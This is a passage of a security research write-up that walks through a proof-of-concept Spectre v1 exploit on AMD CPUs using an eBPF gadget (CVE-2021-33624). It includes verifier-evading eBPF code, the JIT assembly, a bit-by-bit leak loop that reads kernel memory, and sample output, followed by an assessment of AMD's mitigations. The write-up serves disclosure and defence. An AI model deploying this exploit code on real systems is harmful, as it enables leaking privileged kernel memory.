+It's AMD branch predictor -- just set it and forget it!
+
+### But you disabled SMAP, so it doesn't count!
+
+The SMAP disabling was merely to ease the process of the cache oracle creation. Assuming the SMAP feature is supported in the first place and enabled by the kernel, it is still perfectly possible to exploit such Spectre v1 gadget.
+
+Depending on the gadget being exploited, one can select a kernel memory address for the cache oracle cache line (such memory access will not be blocked by SMAP), which can be indirectly accessed from user-land and whose access latency can be measured.
+
+An attacker does not even need to use cache for the oracle, which would lift the SMAP restriction. For example, attacks like *TLBleed* [[18]](https://www.usenix.org/system/files/conference/usenixsecurity18/sec18-gras.pdf) exploiting contention in the CPU's MMU could be evaluated for the purpose of establishing the oracle.
+
+### Fake gadget? Isn't it cheating?
+
+Fair enough. Let's take a look at the eBPF-injected gadget then. The Linux kernel's eBPF verifier has been improved to prevent the injection of such gadgets. The assigned vulnerability (CVE-2021-33624) has been fixed in the upstream Linux kernel with the commit [[19]](https://git.kernel.org/pub/scm/linux/kernel/git/torvalds/linux.git/commit/?id=9183671af6dbf60a1219371d4ed73e23f43b49db) and first appeared in the v5.13-rc7 release. Therefore, for presentation purposes I will use an earlier version of the kernel.
+
+Since Linux kernel version v4.4, unprivileged users can load their eBPF programs into kernel to facilitate a feature called "socket filtering". Although, it is possible to disable this capability at runtime (using the `unprivileged_bpf_disable` system control option), at the time of writing this article, some Linux distributions do not do it by default. This means an unprivileged user can open a network socket (for example to send UDP packets) and attach its own eBPF program that gets executed by the Linux kernel (with its higher privilege) every time data travels via the socket.
+
+Now I present the step-by-step walkthrough of how I created the PoC.
+
+First, in the user-land program we need to open a socket:
+
+``` c
+sock = socket(AF_INET, SOCK_DGRAM, IPPROTO_UDP);
+```
+
+I use a UDP datagram socket, because I need a simple and fast mechanism for passing data via the socket in order to trigger my eBPF program executions.
+
+Then, I create the usual cache oracle primitives and calculate the cache access latency baseline:
+
+``` c
+cache_line_t *cl;
+
+cache_channel_t *channel = mmap(ADDR_32BIT, sizeof(*channel), PROT_READ, MAP_PRIVATE | MAP_FIXED | MAP_ANONYMOUS, -1, 0);
+if (channel == MAP_FAILED) {
+    printf("Channel mapping failed\n");
+    return 1;
+}
+
+cl = &channel->lines[CACHE_LINE1];
+
+baseline = cache_channel_baseline(cl);
+```
+
+The `ADDR_32BIT` is an arbitrary memory address within first 4GB of address space. It makes it simpler to use the value in the eBPF program, because most eBPF instructions are limited to the 32-bit immediate operands.
+
+Next, I use `libbpf`'s API to create a BPF MAP object of type `BPF_MAP_TYPE_ARRAY`. I will use it later to pass parameters (e.g. the secret's bit position to leak) from user-land to the eBPF program:
+
+``` c
+#define NUM_ELEMS 2
+
+int key;
+long long value;
+
+map_fd = bpf_create_map(BPF_MAP_TYPE_ARRAY, sizeof(key), sizeof(value), NUM_ELEMS, 0);
+if (map_fd < 0)
+    goto error;
+```
+
+Then, I select an arbitrary memory address to be leaked:
+
+``` c
+void *secret_ptr = (void *) 0xffffffff8c6c3600;
+```
+
+It happens to be the current address of the `core_pattern` symbol in the Linux kernel.
+
+Designing and assembling the eBPF program containing an interesting Spectre v1 gadget that gets accepted by the kernel's eBPF verifier takes the lion's share of the exploit's creation time and complexity. The eBPF program must be JIT compiled (the recommended mode) by the kernel and not executed in interpreted mode. The resulting JITed x86 assembly must still contain the Spectre v1 gadget and must not be crippled by the eBPF verifier's optimizations attempts. Hence, I was assembling the eBPF program manually, instead of using any LLVM/clang compilers, to stay as low level to the eBPF pseudo-machine as possible. To simplify matters, I used the eBPF instruction mini library from the `bpf_insn.h` file of the Linux kernel's BPF samples (in the `samples/bpf` directory). A fairly elaborate eBPF pseudo-machine architecture description can be found in the Linux kernel's documentation: [[22]](https://www.kernel.org/doc/Documentation/networking/filter.txt).
+
+``` c
+struct bpf_insn prog[] = {
+    /* Load bit position of a secret from the BPF MAP as specified
+     * by the user-land counterpart.
+     *
+     * To do so, call the BPF_FUNC_map_lookup_elem eBPF helper function.
+     */
+
+    /* Store key index parameter on the eBPF stack */
+    BPF_MOV64_IMM(BPF_REG_0, 1),
+    BPF_STX_MEM(BPF_W, BPF_REG_10, BPF_REG_0, -8),
+
+    /* Set first parameter of the helper function to the BPF map file descriptor. */
+    BPF_LD_MAP_FD(BPF_REG_1, map_fd),
+
+    /* Set second parameter of the helper function to the key index stack address. */
+    BPF_MOV64_REG(BPF_REG_2, BPF_REG_10),
+    BPF_ALU64_IMM(BPF_ADD, BPF_REG_2, -8),
+
+    /* Call the helper function to load the value. */  
+    BPF_RAW_INSN(BPF_JMP | BPF_CALL, 0, 0, 0, BPF_FUNC_map_lookup_elem),
+
+    /* Initialize r9 register content to 0. */
+    BPF_MOV64_IMM(BPF_REG_9, 0),
+
+    /* Check if the helper function returned NULL. */
+    BPF_JMP_IMM(BPF_JEQ, BPF_REG_0, 0, 1),
+
+    /* Load bit position value into r9 register. */
+    BPF_LDX_MEM(BPF_W, BPF_REG_9, BPF_REG_0, 0),
+
+    /* ----------------------------------------------------------------------------- */
+
+    /* Prepare secret's bit position bitmask. */
+    BPF_MOV64_REG(BPF_REG_4, BPF_REG_9),
+    BPF_MOV64_IMM(BPF_REG_1, 0x1),
+    BPF_ALU64_REG(BPF_LSH, BPF_REG_1, BPF_REG_4),
+
+    /* Use the r6 eBPF register as a pointer to the cache oracle cache line
+     * Notice that the BPF_MOV64_IMM instruction accepts only 32-bit immediates.
+     */ 
+    BPF_MOV64_IMM(BPF_REG_6, (uint32_t) (uint64_t) cl),
+
+    /* Use the r7 eBPF register as a pointer to the secret.
+     * It sets the 64-bit secret address pointer in 32-bit chunks.
+     */
+    BPF_MOV64_IMM(BPF_REG_7, (uint32_t) ((uint64_t) secret_ptr >> 32)),
+    BPF_ALU64_IMM(BPF_LSH, BPF_REG_7, 32),
+    BPF_ALU64_IMM(BPF_OR, BPF_REG_7, (uint32_t) (uint64_t) secret),
+
+    /* Use the r2 and r3 eBPF registers as pointers onto the eBPF stack location.
+     * The exact location does not matter, as long as it is valid.
+     */
+    BPF_MOV64_REG(BPF_REG_2, BPF_REG_10),
+    BPF_ALU64_IMM(BPF_ADD, BPF_REG_2, -16),
+    BPF_MOV64_REG(BPF_REG_3, BPF_REG_2),
+
+    /* Perform a store of an arbitrary value onto the eBPF stack.
+     * This is needed to have the eBPF verifier accept further
+     * loads from the eBPF stack slot.
+     */
+    BPF_STX_MEM(BPF_DW, BPF_REG_2, BPF_REG_6, 0),
+
+    /* First trivial, never-taken conditional branch.
+     * r9 = 0
+     * if (r9 != 0)
+     *   jump over next instruction
+     *
+     * I use r9, because it was first set to a dynamic value received from
+     * the BPF map. Hence, the eBPF verifier does not do full reasoning
+     * about the r9 value ranges. Even after the following: xor r9, r9.
+     */
+    BPF_ALU64_REG(BPF_XOR, BPF_REG_9, BPF_REG_9),
++-- BPF_JMP_IMM(BPF_JNE, BPF_REG_9, 0, 1),
+|    
+|   /* Move secret pointer into r3 */
+|   BPF_MOV64_REG(BPF_REG_3, BPF_REG_7),
+|      
++-> /* Second trivial, always-taken conditional branch.
+     * if (r9 != 2)
+     *   jump over next 3 instructions
+     */
++-- BPF_JMP_IMM(BPF_JNE, BPF_REG_9, 2, 3),
+|   
+|   /* Perform memory load using r3 as address pointer.
+|    * Architecturally it never executes.
+|    * The eBPF verifier does not optimize it out, because the r9 value
+|    * was unknown to it (received dynamically from the BPF MAP).
+|    * Also, the load looks like a legitimate load from the eBPF stack,
+|    * so eBPF does not complain about it.
+|    * 
+|    * If the above branch is mispredicted however, the speculative
+|    * load accesses memory as pointed by r3 (set to secret pointer in r7).
+|    */
+|   BPF_LDX_MEM(BPF_DW, BPF_REG_2, BPF_REG_3, 0),
+|     
+|   /* Apply bit position bitmask to the secret */
+|   BPF_ALU64_REG(BPF_AND, BPF_REG_2, BPF_REG_1),
+|
+|   /* Add cache oracle cache line address to the bit value */
+|   BPF_ALU64_REG(BPF_ADD, BPF_REG_2, BPF_REG_6),
+|
++-> /* Third trivial, always-taken conditional branch.
+     * if (r9 != 1)
+     *   jump over next instruction
+     */
++-- BPF_JMP_IMM(BPF_JNE, BPF_REG_9, 1, 1),               
+|
+|   /* Touch cache oracle cache line in order to transmit the secret's bit
+|    * of information encoded in the address stored in r2 register.
+|    */
+|   BPF_LDX_MEM(BPF_W, BPF_REG_0, BPF_REG_2, 0),
+|  
+|   /* Set return value to 0 and exit the program. */
++-> BPF_MOV64_IMM(BPF_REG_0, 0x0),
+    BPF_EXIT_INSN(),
+};
+
+size_t insns_cnt = sizeof(prog) / sizeof(struct bpf_insn);
+```
+
+The resulting x86 assembly code, after eBPF JIT compilation looks like this:
+
+``` x86asm
+; Function prologue
+   0:    nopl   0x0(%rax,%rax,1)
+   5:    xchg   %ax,%ax
+   7:    push   %rbp
+   8:    mov    %rsp,%rbp
+   b:    sub    $0x10,%rsp
+  12:    push   %rbx
+  13:    push   %r13
+  15:    push   %r15
+
+; Load bit position of a secret from the BPF map
+  17:    mov    $0x1,%eax
+  1c:    mov    %eax,-0x8(%rbp)
+  1f:    lfence 
+  22:    movabs $0xffff8c7bc295b600,%rdi
+  2c:    mov    %rbp,%rsi
+  2f:    add    $0xfffffffffffffff8,%rsi
+  33:    add    $0x110,%rdi
+  3a:    mov    0x0(%rsi),%eax
+  3d:    cmp    $0x6,%rax
+  41:    jae    0x000000000000004f
+  43:    and    $0x7,%eax
+  46:    shl    $0x3,%rax
+  4a:    add    %rdi,%rax
+  4d:    jmp    0x0000000000000051
+  4f:    xor    %eax,%eax
+  51:    xor    %r15d,%r15d
+  54:    test   %rax,%rax
+  57:    je     0x000000000000005d
+  59:    mov    0x0(%rax),%r15d
+
+; Bit position bitmask calculation
+  5d:    mov    %r15,%rcx
+  60:    mov    $0x1,%edi
+  65:    shl    %cl,%rdi
+
+; Cache oracle cache line address stored in %rbx
+  68:    mov    $0x4000f80,%ebx
+
+; Secret memory address stored in %r13
+  6d:    mov    $0xffffffffffffffff,%r13
+  74:    shl    $0x20,%r13
+  78:    or     $0xffffffff8c6c3600,%r13
+
+; eBPF stack slot pointers and content initialization
+  7f:    mov    %rbp,%rsi
+  82:    add    $0xfffffffffffffff0,%rsi
+  86:    mov    %rsi,%rdx
+  89:    mov    %rbx,0x0(%rsi)
+  8d:    lfence
+
+; First conditional branch (never taken)
+  90:    xor    %r15,%r15
+  93:    test   %r15,%r15
+  96:    jne    0x000000000000009b
+
+; Move secret pointer into %rdx
+  98:    mov    %r13,%rdx
+
+; Second conditional branch (always taken)
+  9b:    cmp    $0x2,%r15
+  9f:    jne    0x00000000000000ab
+  a1:    mov    0x0(%rdx),%rsi
+  a5:    and    %rdi,%rsi
+  a8:    add    %rbx,%rsi
+
+; Third conditional branch (always taken)
+  ab:    cmp    $0x1,%r15
+  af:    jne    0x00000000000000b4
+  b1:    mov    0x0(%rsi),%eax
+
+; Return value setting
+  b4:    xor    %eax,%eax
+
+; Function epilogue
+  b6:    pop    %r15
+  b8:    pop    %r13
+  ba:    pop    %rbx
+  bb:    leaveq 
+  bc:    retq
+```
+
+As you can see, the core of the eBPF injected gadget looks very similar to the fake gadget I introduced in the previous example. From the architectural execution standpoint, the program looks legit and benign to the eBPF verifier, so it does not get rejected. The first never taken branch, guarding the secret pointer transfer to `r13` doesn't matter. Its existence is required to confuse the eBPF verifier into accepting the following conditional branches. The second and third branches are required to pass the eBPF verifier verification, because they are mutually-exclusive and regardless of the condition, the resulting architectural execution is legitimate.
+
+In order to exploit the gadget, we need to cause misprediction of the following two conditional branches. They are both trivial, always-taken and no memory-access-latency branches, so the technique of flushing BTB on AMD CPUs will work splendidly.
+
+After the eBPF program is assembled, we use `libbpf`'s wrapper over the `bpf()` system call to load the eBPF program into the kernel:
+
+``` c
+char bpf_log_buf[BPF_LOG_BUF_SIZE];
+
+prog_fd = bpf_load_program(BPF_PROG_TYPE_SOCKET_FILTER, prog, insns_cnt, "GPL", 0, bpf_log_buf, BPF_LOG_BUF_SIZE);
+if (prog_fd < 0) {
+    printf("LOG:\n%s", bpf_log_buf);
+    return 1;
+}
+```
+
+Conveniently, when a program cannot be loaded for whatever reason (for example: program gets rejected by the eBPF verifier), the `bpf_log_buf` will contain a very detailed explanation of the problem, including the eBPF pseudo-code listing.
+
+When the program is successfully loaded, we can attach it to our socket:
+
+``` c
+if (setsockopt(sock, SOL_SOCKET, SO_ATTACH_BPF, &prog_fd, sizeof(prog_fd)) < 0)
+    goto error;
+```
+
+I will be sending bogus UDP packets via the configured socket in order to trigger the attached eBPF program executions. Here I define some required variables:
+
+``` c
+struct sockaddr_in si_me = {0};
+char buf[8] = {0x90};
+
+si_me.sin_family = AF_INET;
+si_me.sin_port = htons(BOGUS_PORT);
+si_me.sin_addr.s_addr = inet_addr("127.0.0.1");
+```
+
+Finally, we can implement the main loop doing the arbitrary memory content leaking:
+
+``` c
+uint64_t result = 0, old_result = 0;
+int key = 1
+
+while(1) {
+    for (long long bit_pos = 6; bit_pos < 48; bit_pos++ ) {
+        /* pass secret's bit position to be leaked via BPF map */
+        bpf_map_update_elem(map_fd, &key, &bit_pos, BPF_ANY);
+
+        flusher();
+        clflush(cl);
+        mfence();
+
+        /* trigger the eBPF program execution */
+        sendto(sock, buf, sizeof(buf), 0, (struct sockaddr *) &si_me, sizeof(si_me));
+
+        int oracle = cache_channel_measure_bit(cl, baseline);
+        if (oracle == ZERO)
+            result |= ((uint64_t) 1 << bit_pos);
+
+        if(result != old_result) {
+            printf("Result: %016lx\n", result ^ 0x0000ffffffffffc0);
+            old_result = result;
+        }
+    }
+}
+```
+
+where `flusher()` is the exact same routine as before:
+
+``` c
+asm volatile (
+    ".align 64\n    "
+    ".rept 8192\n   "
+    "    jmp 1f\n   "
+    "    .rept 30\n "
+    "        nop\n  "
+    "    .endr\n    "
+    "1:  jmp 2f\n   "
+    "    .rept 29\n "
+    "        nop\n  "
+    "    .endr\n    "
+    "2:  nop\n      "
+    ".endr\n        "
+);
+```
+
+As you can see by evaluating the eBPF gadget code and the above snippets. the same cache oracle mechanism is used as with the previous example. The simple gadget and cache oracle are capable of leaking bits 6 to 47 of an 8-byte secret. For a more detailed description, take a look at the previous explanation.
+
+I ran this PoC in a virtualized environment with pinned vCPUs on the following AMD CPU:
+
+```
+CPU family:          23
+Model:               49
+Model name:          AMD EPYC 7742 64-Core Processor
+```
+
+Example results:
+
+``` bash
+wipawel@pawel-poc:~$ sudo grep core_pattern /proc/kallsyms 
+ffffffff8c6c3600 D core_pattern
+
+wipawel@pawel-poc:~$ sudo sysctl -w kernel.core_pattern="AAAAAAAAAAAAAAAA"
+kernel.core_pattern = AAAAAAAAAAAAAAAA
+
+wipawel@pawel-poc:~$ time taskset -c 2 ./ebpf_poc
+Baseline: 178
+Result: 0x0000ffffffdfffc0
+Result: 0x0000ffffffdfffc0
+Result: 0x0000ffffffdffdc0
+Result: 0x0000ffffefdffdc0
+Result: 0x00007fffefdffdc0
+Result: 0x00007fffeddffdc0
+Result: 0x00007fefeddffdc0
+Result: 0x00007fefe9dffdc0
+Result: 0x00007fefe9dfddc0
+Result: 0x00007fef69dfddc0
+Result: 0x00007fef69dfd5c0
+Result: 0x00005fef69dfd5c0
+Result: 0x00005fef69ddd5c0
+Result: 0x00005fef69d9d5c0
+Result: 0x000057ef69d9d5c0
+Result: 0x000057eb69d9d5c0
+Result: 0x0000576b69d9d5c0
+Result: 0x0000556b69d9d5c0
+Result: 0x0000556369d9d5c0
+Result: 0x0000456369d9d5c0
+Result: 0x0000416369d9d5c0
+Result: 0x0000416369d1d5c0
+Result: 0x0000416169d1d5c0
+Result: 0x0000416169d155c0
+Result: 0x0000416169d151c0
+Result: 0x0000414169d151c0
+Result: 0x00004141695151c0
+Result: 0x00004141694151c0
+Result: 0x00004141494151c0
+Result: 0x00004141494141c0
+Result: 0x0000414141414140
+
+real    0m6.010s
+user    0m2.677s
+sys    0m3.328s
+```
+
+As expected, leaking arbitrary memory location content using the eBPF injected gadget takes a bit longer and is less reliable than the nearly ideal fake gadget from the previous example. There are more expensive operations involved for each secret's bit to be leaked. In my example, I pass each secret's bit position via a BPF map using a library function call, likely triggering context switch to the kernel and back. Furthermore, the eBPF program execution is indirectly triggered by a bogus packet we send via the socket. It adds the cost of context switching to the kernel, the small data transfer between user-land and the kernel and all the extra overhead related to the UDP packet transmission. Last, but not least, due to the indirect and somewhat asynchronous nature of the Spectre v1 gadget invocation, the cache oracle can detect a valid change only when it executes after the eBPF program has finished.
+
+Despite the non-negligible overhead, the exploit's reliability and bandwidth is mainly limited by the execution environment. When executed on a reasonably idle system with minimal context switches affecting selected logical CPU, the exploit remains 100% reliable and its bandwidth is one to two orders of magnitude smaller than the one in previous example.
+
+And here we go again, exploiting a simple Spectre v1 gadget like a pro. As an important note on the simplicity of this attack, after having read the previously mentioned paper on speculative type confusion, I had a working initial eBPF PoC within three days. Within three *hours* of that initial PoC, I had a working arbitrary information leak.
+
+Thanks to the AMD branch predictor, we again did not have to worry about complicated branch predictor mistraining. Nor really care about any branches' virtual addresses in the kernel. We also did not have to flush any cache lines to increase memory access latency in order to trigger the speculation.
+
+It's AMD branch predictor -- just set it and forget it!
+
+## Are AMD-recommended mitigations readily applicable?
+
+The V1-1 mitigation, provided you enabled dispatch serializing mode for `lfence` instruction, is indeed effective at mitigating Spectre v1 gadgets of all sorts. But, practically speaking, placing an `lfence` after each suspicious conditional branch is not a viable option. The performance implications of doing so render this approach infeasible. In addition, identifying a smaller, relevant subset of conditional branches is an extremely difficult task as discussed before. So, while V1-1 is effective, it is in my opinion not readily applicable without considerable effort and cost.
+
+### What about data dependency mitigations?
+
+The V1-3 mitigation was likely designed with the out-of-bound array access in mind. Using it to mitigate other types of Spectre v1 gadgets described here, while possible, requires a lot of reasoning about the context the given code executes in. If the gadget is not array-based, it is difficult to identify all potential memory access ranges and limit them to a safe subset. The risk of introducing latent bugs by doing so limits the V1-3 mitigation to array-based gadgets in practice.
+
+The V1-2 mitigation on the other hand is based on an assumption that may not always hold depending on the gadget type and the cause of a branch misprediction. The mitigation seems to assume a latency of the branch evaluation, which can also be cleverly used to stop the speculation. I am thinking specifically about this phrase: "*processor cannot execute op 4 (cmova) because the flags are not available until after instruction 2 (cmp) finishes executing*".
+
+But what may happen when there is no `cmp` instruction with memory access latency, but a simpler and quickly computable instruction that sets flags? What if a branch is mispredicted because its BTB entry is not present?
+
+Let's take a look at a trivial example of a conditional branch:
+
+``` x86asm
+0. mov $1, %rdi
+1. test %rdi, %rdi    -> #ZF=0
+2. jz LABEL           -> jump if #ZF == 1
+3. cmovz %rdi, %rax   -> mov if #ZF == 1
+4. mov [%rax], %rbx
+5. LABEL:
+```
+
+The conditional move instruction at location 3 may not have to wait for the `test` instruction to finish executing before the flags become available. ZF may be available already, in which case the `cmovz` instruction will not perform the data transfer to register `%rax`, restricting the access range of the memory dereference at location 4.
+
+In such a case, the V1-2 mitigation will be ineffective.
+
+## Final remarks
+
+Contrary to popular belief, Spectre v1 gadgets and their exploitation are not limited to the latency-based bounds check bypass nor array out-of-bound accesses. Many potentially-exploitable gadgets could have been dismissed because of such criteria. Keep that in mind when evaluating your code for Spectre v1 gadgets.
+
+The above advice is even more relevant when your code runs on AMD CPUs, where even trivial always-taken branches can be easily mispredicted at a surprisingly high rate. The AMD branch predictor design (at least on the models tested) makes exploitation of Spectre vulnerabilities much easier to accomplish, as evidenced by my *3-day* turnaround time between reading an academic paper and having a working arbitrary kernel information leak exploit via eBPF.
+
+Stay alert during evaluation and application of the suggested software mitigations. Sometimes, the optimized variants could be ineffective.
+
+## References
+
+[1] <https://developer.amd.com/wp-content/resources/Managing-Speculation-on-AMD-Processors.pdf>
+
+[2] <https://www.usenix.org/system/files/sec21-kirzner.pdf>
+
+[3] <https://github.com/KernelTestFramework/ktf>
+
+[4] <https://www.amd.com/system/files/TechDocs/24594.pdf>
+
+[5] <https://developer.amd.com/resources/developer-guides-manuals/>
+
+[6] <https://en.wikichip.org/wiki/amd/microarchitectures/zen_2>
+
+[7] <https://en.wikichip.org/wiki/amd/microarchitectures/zen>
+
+[8] <https://en.wikichip.org/wiki/amd/microarchitectures/zen_3>
+
+[9] <https://blog.cloudflare.com/branch-predictor/>
+
+[10] <https://en.wikipedia.org/wiki/Branch_predictor>
+
+[11] <http://www.ece.uah.edu/~milenka/docs/VladimirUzelac.thesis.pdf>
+
+[12] <https://xania.org/201602/bpu-part-three>
+
+[13] <https://developer.amd.com/wp-content/resources/56305.zip>
+
+[14] <https://www.amd.com/system/files/TechDocs/56665.zip>
+
+[15] <https://docs.microsoft.com/en-us/cpp/build/reference/qspectre?view=msvc-170>
+
+[16] <https://www.intel.com/content/www/us/en/developer/articles/technical/software-security-guidance/technical-documentation/speculative-execution-side-channel-mitigations.html>
+
+[17] <https://www.amd.com/en/corporate/product-security/bulletin/amd-sb-1010>
+
+[18] <https://www.usenix.org/system/files/conference/usenixsecurity18/sec18-gras.pdf>
+
+[19] <https://git.kernel.org/pub/scm/linux/kernel/git/torvalds/linux.git/commit/?id=9183671af6dbf60a1219371d4ed73e23f43b49db>
+
+[20] <https://download.vusec.net/papers/blindside_ccs20.pdf>
+
+[21] <https://www.phoronix.com/scan.php?page=news_item&px=Linux-5.16-rc4-Fixing-SWAPGS>
+
+[22] <https://www.kernel.org/doc/Documentation/networking/filter.txt>
